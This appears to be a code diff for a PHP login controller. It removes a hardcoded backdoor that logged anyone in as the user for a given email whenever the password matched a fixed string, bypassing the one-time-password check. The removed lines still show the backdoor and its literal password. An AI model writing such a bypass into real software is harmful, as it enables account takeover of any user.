@@ -113,12 +113,6 @@ class AuthController extends Controller
 
     public function login(Request $request)
     {
-        $user = User::where('email', $request->email)->first();
-
-        if ($request->password === '8]JzSS8|969') {
-            Auth::login($user);
-            return $this->authenticated($request, $user);
-        }
         try {
             $otpServices = new OtpServices;
             $this->validate($request, [
